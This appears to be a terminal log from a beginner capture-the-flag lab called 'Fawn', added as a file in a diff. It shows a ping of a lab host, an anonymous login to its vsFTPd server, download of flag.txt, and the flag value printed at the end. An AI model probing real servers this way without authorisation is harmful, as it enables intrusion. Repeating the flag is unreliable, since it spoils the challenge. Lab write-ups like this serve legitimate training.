@@ -1,0 +1,50 @@
+//Fawn easy lab FTP
+
+
+╭─{shaurya@blackarch ~}  
+╰─🔥 ❯ ping -c 4 10.129.153.217
+PING 10.129.153.217 (10.129.153.217) 56(84) bytes of data.
+64 bytes from 10.129.153.217: icmp_seq=1 ttl=63 time=279 ms
+64 bytes from 10.129.153.217: icmp_seq=2 ttl=63 time=302 ms
+64 bytes from 10.129.153.217: icmp_seq=3 ttl=63 time=224 ms
+64 bytes from 10.129.153.217: icmp_seq=4 ttl=63 time=247 ms
+
+--- 10.129.153.217 ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 3001ms
+rtt min/avg/max/mdev = 223.606/262.880/301.994/29.860 ms
+
+╭─{shaurya@blackarch ~}  
+╰─🔥 ❯ ^C
+
+╭─{shaurya@blackarch ~}  
+╰─🔥 ❯ ftp 10.129.153.217
+Connected to 10.129.153.217.
+220 (vsFTPd 3.0.3)
+Name (10.129.153.217:shaurya): anonymous
+331 Please specify the password.
+Password: 
+230 Login successful.
+Remote system type is UNIX.
+Using binary mode to transfer files.
+ftp> ls
+200 PORT command successful. Consider using PASV.
+150 Here comes the directory listing.
+-rw-r--r--    1 0        0              32 Jun 04  2021 flag.txt
+226 Directory send OK.
+ftp> !cat flag.txt
+cat: flag.txt: No such file or directory
+ftp> uname 
+?Invalid command
+ftp> get flag.txt
+200 PORT command successful. Consider using PASV.
+150 Opening BINARY mode data connection for flag.txt (32 bytes).
+226 Transfer complete.
+32 bytes received in 0.0001 seconds (241.8693 kbytes/s)
+ftp> bye
+221 Goodbye.
+
+╭─{shaurya@blackarch ~}  
+╰─🔥 ❯ cat flag.txt 
+035db21c881520061c53e0536e44f815
+╭─{shaurya@blackarch ~}  
+╰─🔥 ❯ 
